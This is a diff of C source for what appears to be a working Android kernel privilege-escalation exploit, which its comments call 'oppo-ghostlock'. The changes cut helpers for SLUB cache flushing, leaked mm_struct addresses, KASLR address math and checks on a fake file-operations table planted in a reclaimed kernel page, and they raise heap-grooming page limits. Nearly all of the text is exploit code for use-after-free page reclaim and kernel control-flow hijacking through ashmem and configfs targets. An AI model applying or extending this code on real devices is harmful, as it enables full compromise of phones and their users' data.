@@ -65,10 +65,6 @@ static int use_oppo_reclaim_teardown(void) {
   return env_flag("OPPO_RECLAIM_TEARDOWN", 0);
 }
 
-static int use_skb_flush_mm_partial(void) {
-  return env_flag("SKB_FLUSH_MM_PARTIAL", 0);
-}
-
 /* Oppo keeps post_ctx[last] open to pin one mm on the slab; close it for
  * QEMU reclaim testing (not used by the real oppo-ghostlock exploit). */
 static int use_skb_close_last_mm(void) {
@@ -97,15 +93,6 @@ static void reclaim_batch_close(int b) {
         reclaim_sv[b][p][i] = -1;
       }
     }
-  }
-}
-
-/* Release the skb pages of the *current* reclaim batch so the page we just
- * leaked (and whose address we know) goes back to the buddy allocator.  Older
- * batches stay open, so the page holding the live fake-fops table survives. */
-void release_current_reclaim_batch(void) {
-  if (reclaim_sv_inited) {
-    reclaim_batch_close(rb_cur);
   }
 }
 
@@ -175,10 +162,6 @@ int kernelsnitch_collisions_ready(void) {
 
 void run_kernelsnitch_bruteforce(void) {
   kernelsnitch_bruteforce(ks);
-}
-
-uintptr_t kernelsnitch_leaked_mm(void) {
-  return ks ? ks->mm_struct : 0;
 }
 
 uintptr_t cleanup_kernelsnitch(void) {
@@ -265,21 +248,6 @@ void disable_rseq_for_thread(void) {
   return;
 }
 
-long futex_op(uint32_t *uaddr, int op, uint32_t val,
-              const struct timespec *timeout, uint32_t *uaddr2,
-              uint32_t val3) {
-  return syscall(SYS_futex, uaddr, op, val, timeout, uaddr2, val3);
-}
-
-long sched_setattr_tid(int tid, int nice_value) {
-  struct local_sched_attr attr;
-  memset(&attr, 0, sizeof(attr));
-  attr.size = sizeof(attr);
-  attr.sched_policy = SCHED_BATCH;
-  attr.sched_nice = nice_value;
-  return syscall(SYS_sched_setattr, tid, &attr, 0);
-}
-
 int try_cache_ashmem_path(const char *path) {
   int fd = open(path, O_RDWR | O_CLOEXEC);
   if (fd < 0) {
@@ -353,10 +321,6 @@ uintptr_t p0_data_alias(uintptr_t image_addr) {
   return ((phys - P0_PHYS_OFFSET) | P0_PAGE_OFFSET);
 }
 
-uintptr_t p0_alias_image_offset(uintptr_t data_alias) {
-  return (data_alias - P0_PAGE_OFFSET) - P0_KERNEL_PHYS_DELTA;
-}
-
 /* Image-address model.
  *
  * Every kernel object this exploit touches (.data/.bss globals such as
@@ -388,11 +352,6 @@ uintptr_t kaslr_image_addr(uintptr_t image_addr) {
 }
 
 uintptr_t text_addr(uintptr_t image_addr) {
-  return kaslr_image_addr(image_addr);
-}
-
-/* All SLIDE_* inputs are link-time image addresses (NOT p0 aliases). */
-uintptr_t slide_canon_addr(uintptr_t image_addr) {
   return kaslr_image_addr(image_addr);
 }
 
@@ -781,46 +740,6 @@ static int verify_fops_on_page(uintptr_t base) {
   return 1;
 }
 
-int verify_reclaimed_kernel_page(uintptr_t base) {
-  uintptr_t read_kva = base + SKB_DATA_DELTA + FOPS_TABLE_OFF + FOPS_READ_OFF;
-  uintptr_t kv[4] = {
-    base + SKB_DATA_DELTA + W0_OFF,
-    read_kva,
-    read_kva + (FOPS_WRITE_OFF - FOPS_READ_OFF),
-    read_kva + (FOPS_IOCTL_OFF - FOPS_READ_OFF),
-  };
-  uint64_t out[4];
-  if (!kprobe_read_quad(kv, out))
-    return 1;   /* no backend: proceed unverified (device flow) */
-  if (out[0] != 1)
-    return 0;
-  if (out[1] != text_addr(CONFIGFS_READ_FILE_JT))
-    return 0;
-  if (out[2] != text_addr(CONFIGFS_WRITE_BIN_FILE_JT))
-    return 0;
-  if (out[3] != text_addr(ASHMEM_IOCTL_JT))
-    return 0;
-  return 1;
-}
-
-/* Free enough mm_structs on this CPU to flush SLUB cpu_partial and run
- * discard_slab() on slabs queued there (including the emptied leak slab). */
-static void flush_mm_cpu_partial(void) {
-  enum { N = MM_CPU_PARTIAL + 2 };
-  int fds[N];
-  size_t n = 0;
-
-  for (; n < N; n++) {
-    fds[n] = clone_memfd();
-    if (fds[n] < 0)
-      break;
-  }
-  for (size_t i = 0; i < n; i++)
-    SYSCHK(close(fds[i]));
-  sched_yield();
-  sched_yield();
-}
-
 /* Top up the order-0 buddy free lists + PCPs right before the leak slab is
  * discarded.  GDB-verified on b0q: without this, the freshly discarded
  * order-3 leak page is split by an order-0 PCP refill (rmqueue_bulk) within
@@ -849,7 +768,7 @@ static void prefill_order0_buddy(void) {
  * reaches the head and is never captured.  The pile is released by
  * order3_hold_end() AFTER the reclaim sends (the capture is secured by
  * then); failure paths release it via cleanup_page_prepare_state(). */
-#define ORDER3_HOLD_PAIRS_MAX 768
+#define ORDER3_HOLD_PAIRS_MAX 1600
 static int order3_hold_sv[ORDER3_HOLD_PAIRS_MAX][2];
 static int order3_hold_pairs;
 static int order3_hold_inited;
@@ -881,7 +800,7 @@ static long buddyinfo_order3_free(void) {
 
 static void order3_hold_begin(const struct msghdr *msg) {
   long target = env_int_range("RECLAIM_ABSORB_TARGET", 0, 0, 64);
-  long max_pages = env_int_range("RECLAIM_ABSORB_MAX_PAGES", 4096, 0, 65536);
+  long max_pages = env_int_range("RECLAIM_ABSORB_MAX_PAGES", 8192, 0, 65536);
   long free3 = buddyinfo_order3_free();
   long before = free3;
   long pages = 0;
@@ -950,28 +869,6 @@ static void drain_reclaim_pair(int pair) {
     if (got <= 0)
       break;
   }
-}
-
-static void release_prepare_drain_markers(void) {
-  size_t drain_triggers = prepare_ctx.mm_cnt / mm_objs_per_slab;
-  for (size_t i = 0; i < drain_triggers; i++) {
-    size_t index = i * mm_objs_per_slab;
-    if (prepare_ctx.memfds[index] >= 0) {
-      SYSCHK(close(prepare_ctx.memfds[index]));
-      prepare_ctx.memfds[index] = -1;
-    }
-  }
-}
-
-static void pre_leak_slab_flush(void) {
-  /* Flush cpu_partial and drain prepare_ctx markers BEFORE closing the
-   * leaked mm_struct.  This way the leaked slab becomes fully empty
-   * the instant memfd_leak closes; discard_slab fires on the same
-   * put_cpu_partial -> unfreeze_partials path without an extra
-   * scheduling round-trip.  No usleep/yield here — we want zero gap
-   * between the close and the first skb-send that reclaims the page. */
-  flush_mm_cpu_partial();
-  release_prepare_drain_markers();
 }
 
 static void abort_prepare_kernel_page(void) {
